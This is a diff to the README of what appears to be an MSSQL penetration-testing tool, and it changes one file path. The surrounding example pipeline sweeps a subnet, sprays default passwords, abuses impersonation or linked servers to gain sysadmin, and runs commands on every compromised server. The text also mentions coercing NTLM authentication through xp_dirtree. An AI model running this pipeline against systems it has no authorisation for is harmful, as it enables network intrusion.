@@ -28,7 +28,7 @@ If you want the latest features replace `@main` with `@dev`.
 Starting from just network access without credentials (classic network pentest), spray known default passwords, abuse user impersonation or linked instances to reach additional servers and execute `whoami` on all servers where you gained *sysadmin* access:
 
 ~~~ bash
-mapcidr -cidr 192.168.178.0/24 | mssql-ping | tee ./instances.json | mssql-spray passwords -c ./assets/default-credentials.txt | tee ./logins.json | mssql-spider -x 'whoami /all'
+mapcidr -cidr 192.168.178.0/24 | mssql-ping | tee ./instances.json | mssql-spray passwords -c ./default-credentials.txt | tee ./logins.json | mssql-spider -x 'whoami /all'
 ~~~
 
 Starting with domain credentials, fetch SPNs of MSSQL servers from BloodHounds database and coerce NTLM authentication from all reachable servers with `xp_dirtree`.
